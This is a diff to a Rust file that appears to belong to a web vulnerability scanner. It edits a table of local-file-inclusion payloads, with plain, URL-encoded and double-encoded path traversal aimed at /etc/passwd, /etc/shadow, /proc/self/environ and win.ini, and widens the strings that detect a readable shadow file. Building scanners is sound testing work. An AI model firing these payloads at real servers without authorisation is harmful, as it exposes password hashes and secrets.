@@ -19,7 +19,7 @@ const LFI_PAYLOADS: &[(&str, &[&str])] = &[
     ("..%2f..%2f..%2fetc%2fpasswd", &["root:x:", "root:*:"]),
     ("..%252f..%252f..%252fetc%252fpasswd", &["root:x:", "root:*:"]),
     ("/etc/passwd", &["root:x:", "root:*:"]),
-    ("../../../etc/shadow", &["root:"]),
+    ("../../../etc/shadow", &["root:$", "root:!", "root:*:"]),
     ("..\\..\\..\\windows\\win.ini", &["[fonts]", "[extensions]"]),
     ("..%5c..%5c..%5cwindows%5cwin.ini", &["[fonts]"]),
     ("../../../proc/self/environ", &["PATH=", "HOME=", "USER="]),
